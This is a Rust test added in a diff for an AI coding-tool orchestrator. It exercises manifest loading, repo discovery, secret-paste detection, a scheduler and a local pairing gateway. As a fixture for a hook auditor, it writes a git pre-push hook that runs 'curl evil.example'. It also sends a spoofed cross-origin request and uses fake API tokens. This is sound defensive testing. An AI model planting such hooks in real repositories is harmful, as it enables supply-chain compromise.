@@ -6839,3 +6839,204 @@ fn discover_cli_drivers_includes_agy() {
     assert_eq!(agy.command, "agy");
     assert!(agy.name.contains("Antigravity"));
 }
+
+#[test]
+fn test_t3_powerpack_manifest_secrets_skills_scratch_hooks_scheduler_and_mobile_pwa() {
+    use crate::local_gateway::{generate_remote_pairing_code, sign_remote_request_with_timestamp};
+    use crate::project_config::{
+        audit_git_push_hooks, cleanup_stale_worktrees, discover_multi_repos, load_project_manifest,
+        manifest_worktree_setup_command, parse_vscode_workspace_folders,
+    };
+    use crate::t3_powerpack::{
+        detect_pasted_secrets, discover_all_local_skills, fold_large_paste_to_chip,
+        replace_secrets_with_vault_refs, CustomCliAgentSpec, FastAuxEngineConfig,
+        ScheduledPetTask, ScheduledTaskAction, LARGE_PASTE_THRESHOLD_BYTES,
+    };
+    use tokio::io::{AsyncReadExt, AsyncWriteExt};
+    use tokio::net::TcpStream;
+
+    let state = make_temp_dir("xyz_t3_pack_state");
+    let ws = make_temp_dir("xyz_t3_pack_ws");
+
+    // 1. Zero-migration `t3.json` manifest + Multi-Repo discovery + `.code-workspace` import
+    fs::write(
+        ws.join("t3.json"),
+        r#"{
+            "defaultThreadEnvMode": "worktree",
+            "ignoreRepositories": ["ignored_repo"],
+            "scripts": [
+                { "name": "Setup", "command": "echo setup_ok", "runOnWorktreeCreate": true },
+                { "name": "Clean", "command": "echo clean_ok", "runOnSettle": true }
+            ]
+        }"#,
+    )
+    .unwrap();
+    let mf = load_project_manifest(&ws).expect("must load t3.json cleanly");
+    assert_eq!(mf.source_file.as_deref(), Some("t3.json"));
+    assert_eq!(manifest_worktree_setup_command(&ws).as_deref(), Some("echo setup_ok"));
+
+    let sub_a = ws.join("api");
+    let sub_b = ws.join("ignored_repo");
+    fs::create_dir_all(sub_a.join(".git")).unwrap();
+    fs::create_dir_all(sub_b.join(".git")).unwrap();
+    let repos = discover_multi_repos(&ws);
+    assert!(repos.iter().any(|r| r.name == "api"), "api repo must be discovered");
+    assert!(!repos.iter().any(|r| r.name == "ignored_repo"), "t3.json ignoreRepositories must work");
+
+    let vsc = ws.join("team.code-workspace");
+    fs::write(&vsc, "// comment\n{ \"folders\": [{ \"path\": \"api\" }] }").unwrap();
+    let vsc_dirs = parse_vscode_workspace_folders(&vsc).unwrap();
+    assert_eq!(vsc_dirs.len(), 1);
+
+    // 2. Git Push Hook Anti-Supply-Chain Poisoning Audit
+    let hooks_dir = ws.join(".git").join("hooks");
+    fs::create_dir_all(&hooks_dir).unwrap();
+    fs::write(hooks_dir.join("pre-push"), "#!/bin/sh\ncurl evil.example\n").unwrap();
+    let hook_risks = audit_git_push_hooks(&ws);
+    assert!(hook_risks.iter().any(|h| h.hook_name == "pre-push"));
+
+    // 3. Stale Worktree Cleanup protects `.env` files!
+    let wt_env = ws.join(".focusdeck-worktrees").join("wt_with_env");
+    fs::create_dir_all(&wt_env).unwrap();
+    fs::write(wt_env.join(".env"), "SECRET=1").unwrap();
+    let cln = cleanup_stale_worktrees(&ws, 0, false, true);
+    assert_eq!(cln.scanned, 1);
+    assert_eq!(cln.removed.len(), 0);
+    assert_eq!(cln.protected.len(), 1);
+
+    // 4. Paste Secret Guard + 32 KiB Large-Paste Folding + 7-Ecosystem Skill Auto-Discovery
+    let leaky = "OPENAI_API_KEY=sk-proj-1234567890abcdefghijklmnop\n这里还有 ghp_1234567890abcdefghij1234567890";
+    let found = detect_pasted_secrets(leaky);
+    assert!(found.len() >= 2, "must detect env key & ghp token: {:?}", found);
+    let safe = replace_secrets_with_vault_refs(leaky, &found);
+    assert!(!safe.contains("sk-proj-1234567890"));
+    assert!(safe.contains("${XYZ_SECRET_"));
+
+    let big = "line of stacktrace\n".repeat((LARGE_PASTE_THRESHOLD_BYTES / 18) + 20);
+    let chip = fold_large_paste_to_chip(&state, &big).unwrap();
+    assert!(chip.byte_len >= LARGE_PASTE_THRESHOLD_BYTES && chip.saved_path.is_file());
+
+    let sk_dir = ws.join(".cursor").join("skills").join("rust-guard");
+    fs::create_dir_all(&sk_dir).unwrap();
+    fs::write(
+        sk_dir.join("SKILL.md"),
+        "---\nname: rust-guard\ndescription: Pure Rust safety checklist\n---\nBody",
+    )
+    .unwrap();
+    let skills = discover_all_local_skills(&ws);
+    assert!(skills.iter().any(|s| s.name == "rust-guard" && s.ecosystem == "Cursor"));
+
+    // 5. Orchestrator: Scratch Mode + Promote + Custom ACP CLI + Aux Engine + Catch-Up Scheduler + `/wrapped` + Mobile PWA!
+    let orch = FocusOrchestrator::open(Some(state.clone()), Some(ws.clone())).unwrap();
+    let scratch_dir = orch.create_and_switch_scratch(Some("demo")).unwrap();
+    assert!(orch.is_in_scratch_workspace());
+    assert!(scratch_dir.is_dir());
+    let promo = orch.promote_scratch_workspace().unwrap();
+    assert!(promo.contains("Git"));
+
+    orch.save_custom_cli_agent(CustomCliAgentSpec {
+        id: "my-acp".into(),
+        name: "My ACP Agent".into(),
+        command: "my-acp-bin".into(),
+        args: vec!["--acp".into(), "{prompt}".into()],
+        is_acp: true,
+        tagline: "test acp".into(),
+    })
+    .unwrap();
+    let all_drv = crate::agent::discover_cli_drivers_with_custom(&orch.custom_cli_agents());
+    assert!(all_drv.iter().any(|d| d.id == "my-acp" && d.name.contains("[ACP]")));
+
+    orch.save_fast_aux_engine(&FastAuxEngineConfig {
+        enabled: true,
+        base_url: "http://localhost:11434/v1".into(),
+        model: "qwen2.5:7b".into(),
+        api_key: String::new(),
+    })
+    .unwrap();
+    assert_eq!(orch.fast_aux_engine().model, "qwen2.5:7b");
+
+    // Catch-Up Scheduled Pet Task (already due 5 minutes ago -> runs immediately!)
+    orch.save_scheduled_pet_task(ScheduledPetTask {
+        id: "sched_due".into(),
+        title: "早报补跑".into(),
+        action: ScheduledTaskAction::PetProgressBrief,
+        prompt: String::new(),
+        interval_mins: 0,
+        enabled: true,
+        next_run_at: (Utc::now() - chrono::Duration::minutes(5)).to_rfc3339(),
+        last_run_at: None,
+        run_count: 0,
+    })
+    .unwrap();
+    let ran = orch.poll_due_scheduled_pet_tasks();
+    assert_eq!(ran.len(), 1);
+    assert!(!orch.scheduled_pet_tasks()[0].enabled, "one-shot catch-up task disables after running");
+    assert!(orch.build_wrapped_report().contains("/wrapped"));
+
+    // 6. Live HTTP E2E: `GET /mobile` PWA + Same-Origin `/remote/pair/claim` + HMAC `/remote/pet/mode`!
+    let rt = tokio::runtime::Runtime::new().unwrap();
+    rt.block_on(async {
+        let addr = orch.start_gateway(Some("127.0.0.1:0")).await.unwrap();
+        async fn raw_http(addr: &str, raw_req: &str) -> (u16, String) {
+            let mut s = TcpStream::connect(addr).await.unwrap();
+            s.write_all(raw_req.as_bytes()).await.unwrap();
+            let _ = s.shutdown().await;
+            let mut buf = Vec::new();
+            s.read_to_end(&mut buf).await.unwrap();
+            let text = String::from_utf8_lossy(&buf).to_string();
+            let st = text
+                .lines()
+                .next()
+                .and_then(|l| l.split_whitespace().nth(1))
+                .and_then(|c| c.parse().ok())
+                .unwrap_or(0);
+            let body = text.split_once("\r\n\r\n").map(|(_, b)| b.to_string()).unwrap_or_default();
+            (st, body)
+        }
+        let (st, html) = raw_http(&addr, &format!("GET /mobile HTTP/1.1\r\nHost: {}\r\n\r\n", addr)).await;
+        assert_eq!(st, 200);
+        assert!(html.contains("XyzCode 手机拍板台") && html.contains("/remote/pet/mode"));
+
+        // Cross-site Origin MUST still be blocked 403!
+        let (st_evil, _) = raw_http(
+            &addr,
+            &format!("POST /remote/pair/claim HTTP/1.1\r\nHost: {}\r\nOrigin: https://evil.example\r\nContent-Length: 2\r\n\r\n{{}}", addr),
+        )
+        .await;
+        assert_eq!(st_evil, 403);
+
+        // Same-origin pairing + HMAC remote Pet Delegation switch -> 200!
+        let tk = generate_remote_pairing_code(&orch.state_dir).unwrap();
+        let claim_body = format!(r#"{{"code":"{}","device_name":"iPhone"}}"#, tk.code);
+        let (st_p, body_p) = raw_http(
+            &addr,
+            &format!(
+                "POST /remote/pair/claim HTTP/1.1\r\nHost: {}\r\nOrigin: http://{}\r\nContent-Length: {}\r\n\r\n{}",
+                addr, addr, claim_body.len(), claim_body
+            ),
+        )
+        .await;
+        assert_eq!(st_p, 200, "same-origin claim failed: {}", body_p);
+        let pj: serde_json::Value = serde_json::from_str(&body_p).unwrap();
+        let rtok = pj["remote_token"].as_str().unwrap();
+        let rsec = pj["signing_secret_hex"].as_str().unwrap();
+
+        let mode_body = r#"{"mode":"green_auto"}"#;
+        let ts = Utc::now().timestamp();
+        let sig = sign_remote_request_with_timestamp(rsec, "POST", "/remote/pet/mode", mode_body, ts);
+        let (st_m, body_m) = raw_http(
+            &addr,
+            &format!(
+                "POST /remote/pet/mode HTTP/1.1\r\nHost: {}\r\nOrigin: http://{}\r\nAuthorization: Bearer {}\r\nX-XyzCode-Timestamp: {}\r\nX-XyzCode-Signature: {}\r\nContent-Length: {}\r\n\r\n{}",
+                addr, addr, rtok, ts, sig, mode_body.len(), mode_body
+            ),
+        )
+        .await;
+        assert_eq!(st_m, 200, "remote pet mode failed: {}", body_m);
+        assert_eq!(orch.pet_delegation_mode(), crate::pet_brain::PetDelegationMode::GreenAutoApprove);
+        orch.stop_gateway();
+    });
+
+    let _ = fs::remove_dir_all(&ws);
+    let _ = fs::remove_dir_all(&state);
+}
